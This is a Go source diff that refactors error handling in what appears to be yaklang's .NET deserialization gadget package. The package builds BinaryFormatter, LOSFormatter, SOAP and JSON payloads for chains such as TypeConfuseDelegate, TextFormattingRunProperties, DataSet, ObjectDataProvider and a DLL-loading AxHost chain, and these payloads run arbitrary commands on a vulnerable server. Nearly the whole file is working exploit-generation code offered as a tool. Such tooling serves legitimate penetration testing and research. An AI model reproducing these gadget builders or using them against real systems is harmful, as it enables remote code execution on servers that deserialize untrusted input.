@@ -1,8 +1,8 @@
 /*
 Package dotnet contains all of the gadget creation functions for use in exploits. Calling a gadget can be as simple as:
 
-	payload, ok := CreateWindowsIdentity("cmd", "/c calc", dotnet.BinaryFormatter)
-	if !ok { return "", false }
+	payload, err := CreateWindowsIdentity("cmd", "/c calc", dotnet.BinaryFormatter)
+	if err != nil { return "", err }
 
 The exceptions are:
   - CreateObjectRef and CreateVeeamCryptoKeyInfo as those take (url string, formatter string) instead.
@@ -37,12 +37,11 @@ import (
 	"encoding/json"
 	"encoding/xml"
 	"fmt"
-	"path/filepath"
+	"math/rand"
+	"path"
 	"strings"
 
-	"github.com/yaklang/yaklang/common/gadget/dotnet/internal/output"
-	"github.com/yaklang/yaklang/common/gadget/dotnet/internal/random"
-	"github.com/yaklang/yaklang/common/gadget/dotnet/internal/transform"
+	"github.com/yaklang/yaklang/common/utils"
 )
 
 //go:embed data
@@ -50,7 +49,7 @@ var data embed.FS
 
 // ReadGadget reads a gadget chain file by gadget name and formatter.
 func ReadGadget(gadgetName, formatter string) ([]byte, error) {
-	gadget, err := data.ReadFile(filepath.Join("data", formatter, gadgetName+".bin"))
+	gadget, err := data.ReadFile(path.Join("data", formatter, gadgetName+".bin"))
 	if err != nil {
 		return nil, fmt.Errorf("dotnet.ReadGadget: %w", err)
 	}
@@ -83,13 +82,11 @@ func Write7BitEncodedInt(value int) []byte {
 }
 
 // TextFormattingRunPropertiesBinaryFormatter serializes a TextFormattingRunProperties gadget chain using the BinaryFormatter formatter.
-func TextFormattingRunPropertiesBinaryFormatter(cmd string) string {
+func TextFormattingRunPropertiesBinaryFormatter(cmd string) (string, error) {
 	// ysoserial.exe -g TextFormattingRunProperties -f BinaryFormatter -c mspaint.exe
 	gadget, err := ReadGadget("TextFormattingRunProperties", BinaryFormatter)
 	if err != nil {
-		output.PrintFrameworkError(err.Error())
-
-		return ""
+		return "", fmt.Errorf("dotnet: read embedded TextFormattingRunProperties gadget: %w", err)
 	}
 
 	const (
@@ -98,18 +95,40 @@ func TextFormattingRunPropertiesBinaryFormatter(cmd string) string {
 	)
 
 	// Replace length-prefixed placeholder command with supplied command
-	escapedCmd := transform.EscapeXML(cmd)
+	escapedCmd, err := escapeXML(cmd)
+	if err != nil {
+		return "", err
+	}
 	gadget = bytes.Replace(gadget, []byte("mspaint.exe"), []byte(escapedCmd), 1)
 	gadget = bytes.Replace(gadget, []byte(xmlLen7Bit), Write7BitEncodedInt(xmlLenBase+len(escapedCmd)), 1)
 
-	return string(gadget)
+	return string(gadget), nil
+}
+
+// escapeXML escapes a string for safe inclusion in XML text content using encoding/xml.
+func escapeXML(s string) (string, error) {
+	var escaped strings.Builder
+	if err := xml.EscapeText(&escaped, []byte(s)); err != nil {
+		return "", fmt.Errorf("dotnet: failed to XML-escape input: %w", err)
+	}
+
+	return escaped.String(), nil
+}
+
+// randomLettersRange returns a random ASCII letter string whose length is in [min,max].
+func randomLettersRange(minLen, maxLen int) string {
+	if maxLen <= minLen {
+		return utils.RandStringBytes(minLen)
+	}
+
+	return utils.RandStringBytes(minLen + rand.Intn(maxLen-minLen+1))
 }
 
 func IsValidXML(data []byte) bool {
 	return xml.Unmarshal(data, new(any)) == nil
 }
 
-func CreateAxHostStateDLL(dllBytes []byte, formatter string) (string, bool) {
+func CreateAxHostStateDLL(dllBytes []byte, formatter string) (string, error) {
 	binaryLibrary := BinaryLibraryRecord{ID: 2, Library: "System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"}
 	className := "System.Windows.Forms.AxHost+State"
 	memberNames := []string{"PropertyBagBinary"}
@@ -119,9 +138,9 @@ func CreateAxHostStateDLL(dllBytes []byte, formatter string) (string, bool) {
 		BinaryTypePrimitiveArray,
 	}
 
-	innerNewGadget, ok := CreateDLLReflection(dllBytes, BinaryFormatter)
-	if !ok {
-		return "", false
+	innerNewGadget, err := CreateDLLReflection(dllBytes, BinaryFormatter)
+	if err != nil {
+		return "", err
 	}
 
 	//  the member here is going to be yet another gadget, should be around 0xc7 37 00 00
@@ -132,42 +151,46 @@ func CreateAxHostStateDLL(dllBytes []byte, formatter string) (string, bool) {
 	}
 
 	classInfo := ClassInfo{ObjectID: 1, Name: className, MemberCount: len(memberNames), MemberNames: memberNames}
-	memberTypeInfo, ok := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	classWithMembersAndTypes := ClassWithMembersAndTypesRecord{ClassInfo: classInfo, LibraryID: 2, MemberTypeInfo: memberTypeInfo, MemberValues: memberValues, BinaryLibrary: binaryLibrary}
 
 	// FINALIZE
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binLibString, _ := binaryLibrary.ToRecordBin()
-	classWithMembersAndTypesString, ok := classWithMembersAndTypes.ToRecordBin()
-	if !ok {
-		return "", false
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	arraySinglePrimitiveRecordString, ok := arraySinglePrimitiveRecord.ToRecordBin()
-	if !ok {
-		return "", false
+	binLibString, err := binaryLibrary.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	classWithMembersAndTypesString, err := classWithMembersAndTypes.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	arraySinglePrimitiveRecordString, err := arraySinglePrimitiveRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 
 	payload := serializationHeaderRecordString + binLibString + classWithMembersAndTypesString + arraySinglePrimitiveRecordString + string(byte(RecordTypeEnumMap["MessageEnd"]))
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	default:
-		output.PrintFrameworkError("Invalid formatter chosen, this formatter supports: 'LOSFormatter', and 'BinaryFormatter'")
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateAxHostStateDLL: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter)", formatter)
 	}
 }
 
 // Serves a DLL in memory, used by CreateAxHostStateDLL.
-func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
+func CreateDLLReflection(dllBytes []byte, formatter string) (string, error) {
 	// This one is so large that it makes more sense to just build the "final" gadget as we go, so that's what is going to happen with this one.
 	var finalGadget string
 	var records []Record
@@ -178,9 +201,9 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 	// SCWMT OBJECTID 1
 	binaryLibrary := BinaryLibraryRecord{ID: 2, Library: "System.Windows.Forms, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"}
 	memberNames := []string{"_items", "_size", "_version"}
-	memberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeObjectArray, BinaryTypePrimitive, BinaryTypePrimitive}, memberNames, []any{PrimitiveTypeEnum["Int32"], PrimitiveTypeEnum["Int32"]})
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeObjectArray, BinaryTypePrimitive, BinaryTypePrimitive}, memberNames, []any{PrimitiveTypeEnum["Int32"], PrimitiveTypeEnum["Int32"]})
+	if err != nil {
+		return "", err
 	}
 	systemClassWithMembersAndTypesID1 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
@@ -215,9 +238,9 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 	binaryLibrary1 := BinaryLibraryRecord{ID: 14, Library: "System.Workflow.ComponentModel, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35"}
 
 	// InnerClassValue
-	memberTypeInfoID4, ok := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeObjectArray}, []string{memberTypeField, "memberDatas"}, []any{"System.UnitySerializationHolder"})
-	if !ok {
-		return "", false
+	memberTypeInfoID4, err := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeObjectArray}, []string{memberTypeField, "memberDatas"}, []any{"System.UnitySerializationHolder"})
+	if err != nil {
+		return "", err
 	}
 
 	classWithMembersAndTypesID4 := ClassWithMembersAndTypesRecord{
@@ -311,15 +334,15 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	// SystemClassWithMembersAndTypesID12
 	ID12MemberNames := []string{"LoadFactor", "Version", "Comparer", "HashCodeProvider", "HashSize", "Keys", "Values"}
-	ID12MemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypeSystemClass, BinaryTypeSystemClass, BinaryTypePrimitive, BinaryTypeObjectArray, BinaryTypeObjectArray}, ID12MemberNames, []any{
+	ID12MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypeSystemClass, BinaryTypeSystemClass, BinaryTypePrimitive, BinaryTypeObjectArray, BinaryTypeObjectArray}, ID12MemberNames, []any{
 		PrimitiveTypeEnum["Single"],
 		PrimitiveTypeEnum["Int32"],
 		"System.Collections.IComparer",
 		"System.Collections.IHashCodeProvider",
 		PrimitiveTypeEnum["Int32"],
 	})
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 	systemClassWithMembersAndTypesID12 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
@@ -351,12 +374,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	// SystemClassWithMembersAndTypesID15
 	ID15MemberNames := []string{"Data", "UnityType", memberAssemblyName}
-	ID15MemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypePrimitive, BinaryTypeString}, ID15MemberNames, []any{
+	ID15MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypePrimitive, BinaryTypeString}, ID15MemberNames, []any{
 		PrimitiveTypeEnum["Int32"],
 	})
 
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 	systemClassWithMembersAndTypesID15 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
@@ -648,13 +671,13 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	// SCWMT O36
 	ID36MemberNames := []string{"Delegate", "method0"}
-	ID36MemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeSystemClass}, ID36MemberNames, []any{
+	ID36MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeSystemClass, BinaryTypeSystemClass}, ID36MemberNames, []any{
 		delegateEntryClass,
 		memberInfoHolderClass,
 	})
 
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 	systemClassWithMembersAndTypesID36 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
@@ -739,12 +762,12 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	// SCWMT O66
 	ID66MemberNames := []string{memberTypeField, "assembly", "target", "targetTypeAssembly", "targetTypeName", "methodName", "delegateEntry"}
-	ID66MemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypeString, BinaryTypeObject, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeSystemClass}, ID66MemberNames, []any{
+	ID66MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypeString, BinaryTypeObject, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeSystemClass}, ID66MemberNames, []any{
 		delegateEntryClass,
 	})
 
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 	systemClassWithMembersAndTypesID66 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
@@ -768,13 +791,13 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	// SCWMT O67
 	ID67MemberNames := []string{"Name", memberAssemblyName, memberClassName, "Signature", "Signature2", "MemberType", "GenericArguments"}
-	ID67MemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypePrimitive, BinaryTypeSystemClass}, ID67MemberNames, []any{
+	ID67MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypePrimitive, BinaryTypeSystemClass}, ID67MemberNames, []any{
 		PrimitiveTypeEnum["Int32"],
 		"System.Type[]",
 	})
 
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 
 	systemClassWithMembersAndTypesID67 := SystemClassWithMembersAndTypesRecord{
@@ -984,7 +1007,7 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	// SCWMT O130
 	ID130MemberNames := []string{"_a", "_b", "_c", "_d", "_e", "_f", "_g", "_h", "_i", "_j", "_k"}
-	ID130MemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive}, ID130MemberNames, []any{
+	ID130MemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive}, ID130MemberNames, []any{
 		PrimitiveTypeEnum["Int32"],
 		PrimitiveTypeEnum["Int16"],
 		PrimitiveTypeEnum["Int16"],
@@ -998,8 +1021,8 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 		PrimitiveTypeEnum["Byte"],
 	})
 
-	if !ok {
-		return "", false
+	if err != nil {
+		return "", err
 	}
 	systemClassWithMembersAndTypesID130 := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
@@ -1028,9 +1051,9 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 	// FINI
 	var recordStringBuilder strings.Builder
 	for _, record := range records {
-		recordString, ok := record.ToRecordBin()
-		if !ok {
-			return "", false
+		recordString, err := record.ToRecordBin()
+		if err != nil {
+			return "", err
 		}
 		recordStringBuilder.WriteString(recordString)
 	}
@@ -1039,20 +1062,18 @@ func CreateDLLReflection(dllBytes []byte, formatter string) (string, bool) {
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(finalGadget), true
+		return FormatLOS(finalGadget), nil
 	case BinaryFormatter:
-		return finalGadget, true
+		return finalGadget, nil
 	default:
-		output.PrintFrameworkError("Invalid formatter chosen, this formatter supports: 'LOSFormatter', and 'BinaryFormatter'")
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateDLLReflection: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter)", formatter)
 	}
 }
 
-func CreateDataSetXMLDiffGram(payloadIn string) (string, bool) {
-	name0 := random.RandLettersRange(3, 9)
-	name1 := random.RandLettersRange(3, 9)
-	name2 := random.RandLettersRange(3, 9)
+func CreateDataSetXMLDiffGram(payloadIn string) (string, error) {
+	name0 := randomLettersRange(3, 8)
+	name1 := randomLettersRange(3, 8)
+	name2 := randomLettersRange(3, 8)
 	string0 := `<xs:schema xmlns="" xmlns:xs="http://www.w3.org/2001/XMLSchema" xmlns:msdata="urn:schemas-microsoft-com:xml-msdata" id="` + name0 + `">
                 <xs:element name="` + name0 + `" msdata:IsDataSet="true" msdata:UseCurrentLocale="true">
                     <xs:complexType>
@@ -1104,32 +1125,36 @@ func CreateDataSetXMLDiffGram(payloadIn string) (string, bool) {
 	memberValues = append(memberValues, BinaryObjectString{ObjectID: 3, Value: string0})
 	memberValues = append(memberValues, BinaryObjectString{ObjectID: 4, Value: string1})
 	classInfo := ClassInfo{ObjectID: 1, Name: className, MemberCount: len(memberNames), MemberNames: memberNames}
-	memberTypeInfo, ok := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
+	if err != nil {
+		return "", err
 	}
 	classWithMembersAndTypes := ClassWithMembersAndTypesRecord{ClassInfo: classInfo, LibraryID: libraryID, MemberTypeInfo: memberTypeInfo, MemberValues: memberValues, BinaryLibrary: binaryLibrary}
-	classWithMembersAndTypesString, ok := classWithMembersAndTypes.ToRecordBin()
-	if !ok {
-		return "", false
+	classWithMembersAndTypesString, err := classWithMembersAndTypes.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binLibString, _ := binaryLibrary.ToRecordBin()
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	binLibString, err := binaryLibrary.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
 
 	payload := serializationHeaderRecordString + binLibString + classWithMembersAndTypesString + string(byte(RecordTypeEnumMap["MessageEnd"]))
 
-	return payload, true
+	return payload, nil
 }
 
-func CreateTextFormattingRunProperties(program string, args string, formatter string) (string, bool) {
+func CreateTextFormattingRunProperties(program string, args string, formatter string) (string, error) {
 	xmlData := fmt.Sprintf(`<ResourceDictionary xmlns="http://schemas.microsoft.com/winfx/2006/xaml/presentation" xmlns:X="http://schemas.microsoft.com/winfx/2006/xaml" xmlns:S="clr-namespace:System;assembly=mscorlib" xmlns:D="clr-namespace:System.Diagnostics;assembly=system"><ObjectDataProvider X:Key="" ObjectType="{X:Type D:Process}" MethodName="Start"><ObjectDataProvider.MethodParameters><S:String>%s</S:String><S:String>%s</S:String></ObjectDataProvider.MethodParameters></ObjectDataProvider></ResourceDictionary>`, program, args)
 
 	// validate the XML
 	if !IsValidXML([]byte(xmlData)) {
-		output.PrintfFrameworkError("Invalid XML, check for possible badchars, XML that was generated: %s", xmlData)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateTextFormattingRunProperties: invalid XML generated for program %q and args %q", program, args)
 	}
 
 	libraryID := 2
@@ -1138,9 +1163,9 @@ func CreateTextFormattingRunProperties(program string, args string, formatter st
 
 	binaryLibrary := BinaryLibraryRecord{ID: libraryID, Library: "Microsoft.PowerShell.Editor, Version=3.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35"}
 	classInfo := ClassInfo{ObjectID: 1, Name: className, MemberCount: len(members), MemberNames: members}
-	memberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypeString}, members, nil) // corresponds to ForegroundBrush (a String)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString}, members, nil) // corresponds to ForegroundBrush (a String)
+	if err != nil {
+		return "", err
 	}
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
 	binaryObject := BinaryObjectString{ObjectID: 3, Value: xmlData}
@@ -1148,38 +1173,42 @@ func CreateTextFormattingRunProperties(program string, args string, formatter st
 	var memberValues []any
 	memberValues = append(memberValues, binaryObject)
 	classWithMembersAndTypes := ClassWithMembersAndTypesRecord{ClassInfo: classInfo, LibraryID: libraryID, MemberTypeInfo: memberTypeInfo, MemberValues: memberValues, BinaryLibrary: binaryLibrary}
-	classWithMembersAndTypesString, ok := classWithMembersAndTypes.ToRecordBin()
-	if !ok {
-		return "", false
+	classWithMembersAndTypesString, err := classWithMembersAndTypes.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binLibString, _ := binaryLibrary.ToRecordBin()
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	binLibString, err := binaryLibrary.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
 	payload := serializationHeaderRecordString + binLibString + classWithMembersAndTypesString + string(byte(RecordTypeEnumMap["MessageEnd"]))
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case SOAPFormatter:
-		xmlData, _, ok := FormatSOAP([]Record{classWithMembersAndTypes})
-		if !ok {
-			return "", false
+		xmlData, _, err := FormatSOAP([]Record{classWithMembersAndTypes})
+		if err != nil {
+			return "", err
 		}
 
-		return xmlData, true
+		return xmlData, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'LOSFormatter', 'BinaryFormatter', 'SOAPFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateTextFormattingRunProperties: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter, SOAPFormatter)", formatter)
 	}
 }
 
-func CreateDataSet(program string, args string, formatter string) (string, bool) {
+func CreateDataSet(program string, args string, formatter string) (string, error) {
 	// Initial vars
-	innerTextFormattingProperties, ok := CreateTextFormattingRunProperties(program, args, BinaryFormatter)
-	if !ok {
-		return "", false
+	innerTextFormattingProperties, err := CreateTextFormattingRunProperties(program, args, BinaryFormatter)
+	if err != nil {
+		return "", err
 	}
 	libraryID := 2
 	className := "System.Data.DataSet"
@@ -1226,17 +1255,17 @@ func CreateDataSet(program string, args string, formatter string) (string, bool)
 	additionalInfo = append(additionalInfo, PrimitiveTypeEnum["Byte"])
 
 	classInfo := ClassInfo{ObjectID: 1, Name: className, MemberCount: len(memberNames), MemberNames: memberNames}
-	memberTypeInfo, ok := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
-	if !ok {
-		return "", false
+	memberTypeInfo, err := getMemberTypeInfo(memberTypes, memberNames, additionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	// Create INNER classWithMembersAndTypes to be used as a member/membervalue of the 'OUTER' classWithMembersAndTypes
 	innerMemberValues = append(innerMemberValues, 1)
 	innerMemberTypeInfoAdditionalInfos = append(innerMemberTypeInfoAdditionalInfos, PrimitiveTypeEnum["Int32"])
-	innerMemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypePrimitive}, []string{memberValueField}, innerMemberTypeInfoAdditionalInfos)
-	if !ok {
-		return "", false
+	innerMemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive}, []string{memberValueField}, innerMemberTypeInfoAdditionalInfos)
+	if err != nil {
+		return "", err
 	}
 
 	innerClassWithMembersAndTypes := ClassWithMembersAndTypesRecord{
@@ -1280,39 +1309,46 @@ func CreateDataSet(program string, args string, formatter string) (string, bool)
 
 	// Put it all together then format & send it
 	serializationHeaderRecord := SerializationHeaderRecord{RootID: 1, HeaderID: -1}
-	serializationHeaderRecordString, _ := serializationHeaderRecord.ToRecordBin()
-	binLibString, _ := binaryLibrary.ToRecordBin()
-	classWithMembersAndTypesString, ok := classWithMembersAndTypes.ToRecordBin()
-	if !ok {
-		return "", false
+	serializationHeaderRecordString, err := serializationHeaderRecord.ToRecordBin()
+	if err != nil {
+		return "", err
 	}
-	arraySinglePrimitiveRecordString, _ := arraySinglePrimitiveRecord.ToRecordBin()
+	binLibString, err := binaryLibrary.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	classWithMembersAndTypesString, err := classWithMembersAndTypes.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
+	arraySinglePrimitiveRecordString, err := arraySinglePrimitiveRecord.ToRecordBin()
+	if err != nil {
+		return "", err
+	}
 
 	payload := serializationHeaderRecordString + binLibString + classWithMembersAndTypesString + arraySinglePrimitiveRecordString + string(byte(RecordTypeEnumMap["MessageEnd"]))
 
 	switch formatter {
 	case LOSFormatter:
-		return FormatLOS(payload), true
+		return FormatLOS(payload), nil
 	case BinaryFormatter:
-		return payload, true
+		return payload, nil
 	case SOAPFormatterWithExceptions:
 		return FormatSOAPWithExceptions([]Record{classWithMembersAndTypes, arraySinglePrimitiveRecord})
 	case SOAPFormatter:
-		xmlData, _, ok := FormatSOAP([]Record{classWithMembersAndTypes, arraySinglePrimitiveRecord})
-		if !ok {
-			return "", false
+		xmlData, _, err := FormatSOAP([]Record{classWithMembersAndTypes, arraySinglePrimitiveRecord})
+		if err != nil {
+			return "", err
 		}
 
-		return xmlData, true
+		return xmlData, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'LOSFormatter', 'BinaryFormatter', 'SOAPFormatter', 'SOAPFormatterWithExceptions'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateDataSet: unsupported formatter %q (supported: BinaryFormatter, LOSFormatter, SOAPFormatter, SOAPFormatterWithExceptions)", formatter)
 	}
 }
 
 // ObjectDataProvider.
-func CreateObjectDataProvider(program string, args string, formatter string) (string, bool) {
+func CreateObjectDataProvider(program string, args string, formatter string) (string, error) {
 	gadget := map[string]any{
 		jsonTypeField: "System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
 		"MethodName":  "Start",
@@ -1328,26 +1364,22 @@ func CreateObjectDataProvider(program string, args string, formatter string) (st
 	// validating the output as JSON
 	jsonData, err := json.Marshal(gadget)
 	if err != nil {
-		output.PrintfFrameworkError("Error serializing to JSON: %v", err)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateObjectDataProvider: failed to marshal JSON payload: %w", err)
 	}
 	payload := string(jsonData)
 
 	switch formatter {
-	case "JSONFormatter":
-		return payload, true
+	case JSONFormatter:
+		return payload, nil
 	case "":
-		return payload, true
+		return payload, nil
 	default:
-		output.PrintfFrameworkError("Invalid formatter specified for this gadget type. Requested: %s, supported: 'JSONFormatter'", formatter)
-
-		return "", false
+		return "", fmt.Errorf("dotnet: CreateObjectDataProvider: unsupported formatter %q (supported: JSONFormatter)", formatter)
 	}
 }
 
 // TypeConfuseDelegate.
-func CreateTypeConfuseDelegate(program string, args string, formatter string) (string, bool) {
+func CreateTypeConfuseDelegate(program string, args string, formatter string) (string, error) {
 	mscorlibString := mscorlibAssembly
 	mscorlibSystemString := "System.String, " + mscorlibString
 	systemlibString := "System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"
@@ -1375,10 +1407,10 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 		Name:        delegateEntryClass,
 		MemberNames: obj8MemberNames,
 	}
-	// innerMemberTypeInfo, ok := getMemberTypeInfo([]string{BinaryTypePrimitive}, []string{memberValueField}, innerMemberTypeInfoAdditionalInfos)
-	obj8MemberTypeInfo, ok := getMemberTypeInfo(obj8MemberTypes, obj8MemberNames, obj8additionalInfo)
-	if !ok {
-		return "", false
+	// innerMemberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypePrimitive}, []string{memberValueField}, innerMemberTypeInfoAdditionalInfos)
+	obj8MemberTypeInfo, err := getMemberTypeInfo(obj8MemberTypes, obj8MemberNames, obj8additionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	obj8 := SystemClassWithMembersAndTypesRecord{
@@ -1407,9 +1439,9 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 		Name:        memberInfoHolderClass,
 		MemberNames: obj9MemberNames,
 	}
-	obj9MemberTypeInfo, ok := getMemberTypeInfo(obj9MemberTypes, obj9MemberNames, obj9additionalInfo)
-	if !ok {
-		return "", false
+	obj9MemberTypeInfo, err := getMemberTypeInfo(obj9MemberTypes, obj9MemberNames, obj9additionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	obj9 := SystemClassWithMembersAndTypesRecord{
@@ -1432,9 +1464,9 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	obj1AdditionalInfo = append(obj1AdditionalInfo, fmt.Sprintf("System.Collections.Generic.ComparisonComparer`1[[%s]]", mscorlibSystemString))
 	obj1AdditionalInfo = append(obj1AdditionalInfo, PrimitiveTypeEnum["Int32"])
 
-	obj1MemberTypeInfo, ok := getMemberTypeInfo(obj1MemberTypes, obj1MemberNames, obj1AdditionalInfo)
-	if !ok {
-		return "", false
+	obj1MemberTypeInfo, err := getMemberTypeInfo(obj1MemberTypes, obj1MemberNames, obj1AdditionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	obj1ClassInfo := ClassInfo{
@@ -1460,9 +1492,9 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	obj3AdditionalInfo = append(obj3AdditionalInfo, "System.DelegateSerializationHolder")
 
-	obj3MemberTypeInfo, ok := getMemberTypeInfo(obj3MemberTypes, obj3MemberNames, obj3AdditionalInfo)
-	if !ok {
-		return "", false
+	obj3MemberTypeInfo, err := getMemberTypeInfo(obj3MemberTypes, obj3MemberNames, obj3AdditionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	obj3ClassInfo := ClassInfo{
@@ -1500,9 +1532,9 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	obj5AdditionalInfo = append(obj5AdditionalInfo, memberInfoHolderClass)
 	obj5AdditionalInfo = append(obj5AdditionalInfo, memberInfoHolderClass)
 
-	obj5MemberTypeInfo, ok := getMemberTypeInfo(obj5MemberTypes, obj5MemberNames, obj5AdditionalInfo)
-	if !ok {
-		return "", false
+	obj5MemberTypeInfo, err := getMemberTypeInfo(obj5MemberTypes, obj5MemberNames, obj5AdditionalInfo)
+	if err != nil {
+		return "", err
 	}
 
 	obj5ClassInfo := ClassInfo{
